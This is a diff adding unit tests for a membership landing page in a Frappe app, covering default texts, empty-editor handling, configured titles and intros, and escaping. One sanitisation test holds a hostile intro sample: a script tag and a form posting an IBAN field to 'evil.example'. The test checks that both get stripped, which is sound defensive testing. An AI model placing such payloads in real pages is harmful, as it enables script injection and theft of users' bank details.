@@ -244,6 +244,73 @@ class TestWordLidPage(ApplicationDoorMixin, VereningingenUnitTestCase):
         self.assertEqual(response.status_code, 200)
         self.assertIn(f'href="/word-lid/{door.slug}"', response.get_data(as_text=True))
 
+    def _set_landing_text(self, title="", intro=""):
+        """Singles are not rolled back by every path, so restore the two values explicitly (#4255)."""
+        for field, value in (("landing_title", title), ("landing_intro", intro)):
+            previous = frappe.db.get_single_value("Verenigingen Settings", field)
+            frappe.db.set_single_value("Verenigingen Settings", field, value)
+            self.addCleanup(frappe.db.set_single_value, "Verenigingen Settings", field, previous)
+
+    def _landing_h1_and_title(self):
+        html = self._page_get("word-lid").get_data(as_text=True)
+        h1 = re.search(r"<h1[^>]*>(.*?)</h1>", html, re.S)
+        page_title = re.search(r"<title[^>]*>(.*?)</title>", html, re.S)
+        self.assertTrue(h1 and page_title, "control: the landing page has an h1 and a <title>")
+        return html, h1.group(1).strip(), page_title.group(1).strip()
+
+    def test_landing_text_defaults_when_settings_are_empty_4255(self):
+        self._set_landing_text("", "")
+        html, h1, page_title = self._landing_h1_and_title()
+        self.assertEqual(h1, "Become a member")
+        self.assertIn("Become a member", page_title)
+        self.assertIn("Choose the membership that suits you.", html)
+
+    def test_a_cleared_editor_counts_as_empty_4255(self):
+        """Frappe's Text Editor saves an emptied editor as an empty paragraph, not as "": that must still
+        mean "use the default", not suppress the subtitle behind an empty block."""
+        cleared = '<div class="ql-editor read-mode"><p><br></p></div>'
+        self._set_landing_text("", cleared)
+        html = self._page_get("word-lid").get_data(as_text=True)
+        self.assertIn("Choose the membership that suits you.", html)
+        self.assertNotIn("ql-editor", html)
+
+        door = self._door(title="Lege introdeur")
+        frappe.db.set_value("Membership Application Door", door.name, "intro_text", cleared)
+        self.assertNotIn("ql-editor", self._render_page_html(door.slug), "no empty intro block on a door")
+
+    def test_an_image_only_intro_is_not_treated_as_empty_4255(self):
+        self._set_landing_text("", '<p><img src="/files/landing-4255.png"></p>')
+        html = self._page_get("word-lid").get_data(as_text=True)
+        self.assertIn("/files/landing-4255.png", html)
+        self.assertNotIn("Choose the membership that suits you.", html)
+
+    def test_configured_landing_title_fills_h1_and_page_title_4255(self):
+        self._set_landing_text("Zorgvuldig Kiezen Vandaag", "")
+        _html, h1, page_title = self._landing_h1_and_title()
+        self.assertEqual(h1, "Zorgvuldig Kiezen Vandaag")
+        self.assertIn("Zorgvuldig Kiezen Vandaag", page_title)
+        self.assertNotIn("Become a member", page_title)
+
+    def test_configured_landing_intro_replaces_the_subtitle_4255(self):
+        self._set_landing_text("", "<p>Welkom bij <b>onze</b> toegangspoort</p>")
+        html, _h1, _title = self._landing_h1_and_title()
+        self.assertTrue("<b>onze</b>" in html, "intro renders as HTML")
+        self.assertFalse("Choose the membership that suits you." in html, "intro replaces the subtitle")
+
+    def test_landing_title_is_escaped_and_intro_is_sanitised_4255(self):
+        hostile = (
+            '<p>Intro-tekst</p><script>alert(1)</script><a href="/elders">x</a>'
+            '<form action="//evil.example"><input name="iban"></form>'
+        )
+        self._set_landing_text("Titel <b>vet</b>", hostile)
+        html, h1, page_title = self._landing_h1_and_title()
+        self.assertTrue("Intro-tekst" in html, "control: the intro is rendered")
+        self.assertFalse("<b>vet</b>" in html, "title markup must not render")
+        self.assertIn("&lt;b&gt;vet&lt;/b&gt;", h1)
+        self.assertIn("&lt;b&gt;vet&lt;/b&gt;", page_title)
+        self.assertFalse("<script>alert(1)" in html, "script must be stripped")
+        self.assertFalse("evil.example" in html, "no form posting elsewhere")
+
     def test_door_title_is_rendered_escaped(self):
         door = self._door(title="Deur <b>x</b>")
         for html in (self._render_page_html(door.slug), self._page_get("word-lid").get_data(as_text=True)):
